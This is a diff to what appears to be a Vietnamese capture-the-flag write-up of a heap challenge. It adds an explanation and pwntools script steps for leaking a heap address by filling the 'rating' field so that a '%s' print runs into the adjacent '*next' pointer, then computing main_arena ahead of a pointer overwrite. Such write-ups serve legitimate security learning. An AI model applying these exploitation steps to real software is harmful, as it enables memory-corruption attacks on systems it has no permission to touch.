@@ -38,9 +38,52 @@ Vì trước đó ta đã có thể ghi đè lên con trỏ `*next` nên có th�
 Trước khi ghi đè con trỏ `*next` thì ta cần leak Heap trước. 
 
 ## Leak Heap
-Trong hàm `show_account_info()` sẽ in dữ liệu trong tài khoản bao gồm `rating`
+Trong hàm `show_account_info()` sẽ in dữ liệu trong tài khoản bao gồm `rating`.
+
 <img width="677" height="285" alt="Screenshot 2026-12-10 152825" src="https://github.com/user-attachments/assets/d7536ff7-1645-4fa8-af96-3b0b5a375c14" />
 
 Địa chỉ Heap nằm ngay trong `*next` Và `rating` nằm ngay trên.
 
-Format là `%s` nên có thể in đến khi gặp NULL BYTE.  Nếu nhập 0x8 BYTES vào `rating` thì có thể nối chuỗi tới địa chỉ bên dưới.
+Format `%s` sẽ in đến khi gặp NULL BYTE.  Nếu nhập 0x8 BYTES vào `rating` thì có thể nối chuỗi tới địa chỉ bên dưới.
+
+Script:
+
+Tạo tài khoản đầu tiên làm nới chứa con trỏ `*next` để leak:
+
+    p.sendlineafter(b'choice:',b'1')    
+    p.sendlineafter(b'username:',b'0')
+    p.sendlineafter(b'password:',b'1')
+    p.sendlineafter(b'number:',b'1')
+    p.sendlineafter(b'balance:',b'1')
+    p.sendlineafter(b'(MB):',b'1')
+    p.sendlineafter(b'minutes:',b'1')
+
+Tạo tài khoản nữa thì `*next` ở tài khoản đầu mới có nơi để trỏ đến:
+    
+    p.sendlineafter(b'choice:',b'1')      
+    p.sendlineafter(b'username:',b'1')
+    p.sendlineafter(b'password:',b'1')
+    p.sendlineafter(b'number:',b'1')
+    p.sendlineafter(b'balance:',b'1')
+    p.sendlineafter(b'(MB):',b'1')
+    p.sendlineafter(b'minutes:',b'1')
+
+Đăng nhập tài khoản đầu tiên:
+
+    p.sendlineafter(b'choice:',b'2')
+    p.sendlineafter(b'username:',b'0')
+    p.sendlineafter(b'password:',b'1')
+
+
+Ghi đè `rating` và nối chuỗi leak Heap:
+
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'(MB) to use:',b'0')
+    p.sendlineafter(b'minutes to use:',b'0')
+    p.sendafter(b'(1-5):',b'A'*8)
+
+    p.sendlineafter(b'choice:',b'5')
+    p.recvuntil(b'A'*8)
+    heap_leak=u64(p.recv(6)+b'\x00\x00')
+    main_arena=heap_leak+0x360
+
